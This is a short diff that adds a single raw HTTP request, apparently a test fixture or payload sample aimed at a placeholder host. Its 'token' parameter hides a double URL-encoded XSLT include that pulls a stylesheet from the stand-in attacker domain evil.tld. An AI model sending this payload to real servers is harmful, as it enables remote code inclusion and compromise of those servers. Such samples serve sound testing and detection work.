@@ -1,0 +1,4 @@
+GET /a?token=%253Cxsl%253Ainclude%2Bhref%253D%2522http%253A%252F%252Fevil.tld%252Fx.xsl%2522%252F%253E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
